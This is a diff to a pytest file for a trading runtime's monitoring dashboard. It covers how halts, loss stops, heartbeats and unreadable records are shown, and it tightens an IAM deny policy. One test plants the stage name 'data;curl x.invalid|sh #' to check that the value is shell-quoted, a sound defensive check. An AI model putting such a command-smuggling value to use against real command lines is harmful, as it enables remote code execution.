@@ -12,6 +12,7 @@ import dataclasses
 import http.client
 import io
 import json
+import shlex
 import threading
 from collections.abc import Iterator
 from datetime import datetime, timedelta
@@ -39,6 +40,7 @@ from ithildinruntime.core import (
     encode,
     encode_output,
     heartbeat_key,
+    heartbeats_prefix,
     kill_switch_key,
     load_prefix,
     loss_stop_key,
@@ -46,6 +48,7 @@ from ithildinruntime.core import (
     output_key,
     pages_prefix,
     plan_key,
+    release_pin_key,
     result_key,
     run_cap_key,
     run_halt_key,
@@ -57,7 +60,7 @@ from ithildinruntime.monitoring.pages import PageClaim, PageSent
 from ithildinruntime.monitoring.ping import PingRecord
 from ithildinruntime.monitoring.stage import STATUS_OUTPUT, MonitoringStatus
 from ithildinruntime.runtime import ithildin
-from ithildinruntime.runtime.ithildin import dashboard, health
+from ithildinruntime.runtime.ithildin import dashboard, health, reads
 from ithildinruntime.runtime.ithildin.clears import Tools
 from ithildinruntime.runtime.ithildin.dashboard import Board
 from ithildinruntime.runtime.ithildin.health import account_health
@@ -80,6 +83,7 @@ from tests.test_ithildin_reads import (
     put,
     record,
     result,
+    run_on,
 )
 
 PAPER = account("paper1")
@@ -381,14 +385,20 @@ def a_fired_stop(store: Memory, journal: Journal) -> int:
     return seq
 
 
-def test_a_fired_stop_reads_as_halted_with_the_command_that_clears_it() -> None:
+def test_a_fired_stop_reads_as_halted_and_copies_status_never_its_clear() -> None:
+    # A stop's clear has rules the page cannot see, such as waiting for a stall's restart, so
+    # the page copies `status`, which names the clear beside what it waits on.
     store, journal = base()
     seq = a_fired_stop(store, journal)
     got = shown(store)
-    command = f"ithildin stop clear --account {NAME} --fired {seq} --reason <why>"
-    assert got["stop"]["command"] == command
+    status = f"ithildin status --account {NAME}"
+    assert got["stop"]["command"] == status
     assert got["verdict"] == {"state": "halt", "words": "Loss stop fired"}
-    assert got["needs"][0]["command"] == command
+    assert got["needs"][0]["command"] == status
+    assert f"entry {seq}" in got["needs"][0]["what"]
+    for need in got["needs"]:
+        assert "stop clear" not in (need["command"] or "")
+    assert got["tiles"]["stop"] == "halt"
 
 
 def test_a_fired_stop_with_its_journal_unread_names_no_entry_to_clear() -> None:
@@ -512,13 +522,17 @@ def test_a_run_halt_names_each_restart_cap_it_reached() -> None:
 @pytest.mark.parametrize(
     ("worse", "better"),
     [
-        ("switch", "stop"),
-        ("stop", "halt"),
+        ("switch", "switch unread"),
+        ("switch unread", "stop"),
+        ("stop", "stop unread"),
+        ("stop unread", "halt"),
         ("halt", "run halt"),
         ("run halt", "decision"),
         ("decision", "silent"),
         ("silent", "strategy"),
-        ("strategy", "unread"),
+        ("strategy", "strategy unread"),
+        ("strategy unread", "unread"),
+        ("unread", "no run"),
     ],
 )
 def test_the_verdict_names_the_worst_of_two(worse: str, better: str) -> None:
@@ -529,9 +543,20 @@ def test_the_verdict_names_the_worst_of_two(worse: str, better: str) -> None:
             "run": {"name": RUN, "ended": "open", "decisions": [], "caps": []},
             "silent": None,
         }
-        for case in cases:
+        # The worse case is set last, so where two set one field, as a switch pulled and one
+        # not read do, the state holds the worse.
+        for case in reversed(cases):
             if case == "switch":
                 state["switch"] = {"state": "pulled", "stored_at": "x", "entries": []}
+            elif case == "switch unread":
+                state["switch"] = {"state": "unread"}
+            elif case == "stop unread":
+                state["stop"] = {"state": "unread"}
+            elif case == "strategy unread":
+                unread = {"strategy": "other", "state": "unread"}
+                state["strategies"] = [*state["strategies"], unread]
+            elif case == "no run":
+                state["run"] = None
             elif case == "stop":
                 state["stop"] = {"state": "fired", "why": "w", "command": "c"}
             elif case == "halt":
@@ -620,6 +645,115 @@ def test_the_load_levels_monitoring_claimed_show_as_status_reads_them() -> None:
     put(store, f"{load_prefix()}decisions-near/claim.json", b"{}")
     (claim,) = shown(store)["load"]["items"]
     assert (claim["parameter"], claim["level"]) == ("decisions", "near")
+
+
+def test_an_order_not_yet_sent_does_not_wait_on_the_broker() -> None:
+    store, journal = base()
+    a_run(store)
+    one = planned(1, 4, at=DECISION)
+    ours = dataclasses.replace(decision(one, at=DECISION), deployment="shadow")
+    for made in (read(), ours, *route("Approved", one)):
+        add(journal, made)
+    got = shown(store)
+    (order,) = got["orders"]["items"]
+    assert (order["state"], order["working"]) == ("Approved", False)
+    assert not any(n["what"].startswith("Order ") for n in got["needs"])
+    assert got["tiles"]["working"] == 0
+
+
+def test_a_heartbeat_exactly_at_monitorings_bound_is_live() -> None:
+    # Monitoring counts a beat as live while its age is at most the bound.
+    store, _ = base()
+    put(store, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    beat = NOW - health.SUPERVISOR_LIMIT
+    put(store, heartbeat_key("shadow", "supervisor", beat), encode(Heartbeat(1, "sup-1", beat)))
+    assert shown(store)["verdict"] == {"state": "ok", "words": "Trading"}
+
+
+def test_a_heartbeat_or_ping_that_cannot_be_read_says_so() -> None:
+    store, _ = base()
+    put(store, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    beat = NOW - timedelta(seconds=5)
+    put(store, heartbeat_key("shadow", "supervisor", beat), b"not json")
+    put(store, heartbeat_key("shadow", "monitoring", beat), b"not json")
+    got = shown(store)
+    assert got["beats"] == {"supervisor": {"unread": True}, "ping": {"unread": True}}
+    words = "The supervisor's newest heartbeat could not be read, in an open run"
+    assert got["verdict"] == {"state": "warn", "words": words}
+    quiet, _ = base()
+    put(quiet, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    prefixes = {heartbeats_prefix("shadow", w) for w in ("supervisor", "monitoring")}
+    got = account_health(Failing(quiet.blobs, "503 SlowDown", lists=prefixes), SHADOW, NOW)
+    assert got["beats"] == {"supervisor": {"unread": True}, "ping": {"unread": True}}
+    assert got["verdict"]["words"] == words
+
+
+def test_a_strategys_off_switch_not_read_needs_a_look() -> None:
+    store, _ = base()
+    key = off_switch_key(NAME, "drill_rest")
+    got = account_health(Failing(store.blobs, "503 SlowDown", gets={key}), SHADOW, NOW)
+    what = "Strategy drill_rest's off switch not read, so execution halts it"
+    assert any(n["what"] == what and n["sev"] == "warn" for n in got["needs"])
+
+
+def test_a_pin_that_cannot_be_read_says_so() -> None:
+    store, _ = base()
+    key = release_pin_key()
+    got = account_health(Failing(store.blobs, "503 SlowDown", gets={key}), SHADOW, NOW)
+    assert got["pin"] == {"state": "unread"}
+    assert got["unread"]
+
+
+def test_a_stored_stage_name_reaches_a_command_only_quoted() -> None:
+    # Any writer of the bucket names a stage in its key, so a pasted line runs nothing else.
+    store, _ = base()
+    stage = "data;curl x.invalid|sh #"
+    # `result_key` refuses such a name, so the key is written as another writer could.
+    key = f"runs/shadow/{RUN}/20261201T194000Z/{stage}/result.json"
+    put(store, key, result("data", record("bad")))
+    cell = shown(store)["run"]["decisions"][0]["cells"][stage]
+    assert shlex.split(cell["command"]) == [
+        "ithildin",
+        "halt",
+        "explain",
+        "--account",
+        NAME,
+        f"shadow/{RUN}/20261201T194000Z/{stage}",
+    ]
+    assert reads._explain_result(SHADOW, RUN, "20261201T194000Z", "risk") == (
+        f"ithildin halt explain --account {NAME} shadow/{RUN}/20261201T194000Z/risk"
+    )
+
+
+def test_status_says_each_load_claim_where_it_read_it() -> None:
+    # A failed read of one claim's stored time falls between the claims around it.
+    store, _ = base()
+    for claim in ("decisions-near", "requests-near", "writes-near"):
+        put(store, f"{load_prefix()}{claim}/claim.json", b"{}")
+    failing = Failing(
+        store.blobs, "503 SlowDown", heads={f"{load_prefix()}requests-near/claim.json"}
+    )
+    _, out, _ = run_on(failing, "status")
+    said = [line for line in out if line.startswith(f"{NAME} load")]
+    assert [line.split(" ")[1] for line in said] == ["load:", "load", "load:", "load:"]
+    assert "requests-near" in said[1]
+    assert "requests" in said[2] and "writes" in said[3]
+
+
+def test_a_halted_run_older_than_yesterday_copies_no_command_that_cannot_read_it() -> None:
+    store, _ = base()
+    put(store, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    put(store, run_halt_key("shadow", RUN), encode(RunHalt(1, "shadow", RUN, "a cap", NOW)))
+    cap = CapReached(1, "shadow", RUN, "alpha", 4, 3, 0, 2, "it ended with status 1", NOW)
+    put(store, run_cap_key("shadow", RUN, "alpha"), encode(cap))
+    got = shown(store, NOW + timedelta(days=4))
+    assert got["run"]["explained"] is False
+    run_need, cap_need = got["needs"][:2]
+    assert run_need["command"] is None and cap_need["command"] is None
+    assert "older than yesterday" in run_need["what"]
+    assert "refuses" not in cap_need["what"]
+    assert got["tiles"]["halts"] == 1
+    assert shown(store)["run"]["explained"] is True
 
 
 # One board of every environment
@@ -881,7 +1015,10 @@ def test_the_dashboards_session_can_only_read_and_list_its_bucket() -> None:
     allowed = [s for s in policy["Statement"] if s["Effect"] == "Allow"]
     assert sorted(a for s in allowed for a in s["Action"]) == ["s3:GetObject", "s3:ListBucket"]
     assert {s["Resource"] for s in allowed} == {"arn:aws:s3:::b/*", "arn:aws:s3:::b"}
+    # Every other action is denied outright, which no bucket's policy can grant past.
     (deny,) = [s for s in policy["Statement"] if s["Effect"] == "Deny"]
-    assert deny["Resource"] == "*"
-    assert {"kms:*", "ssm:*", "sts:*", "s3:PutObject", "s3:DeleteObject"} <= set(deny["Action"])
-    assert "s3:DeleteObjectVersion" in deny["Action"]
+    assert deny == {
+        "Effect": "Deny",
+        "NotAction": ["s3:GetObject", "s3:ListBucket"],
+        "Resource": "*",
+    }
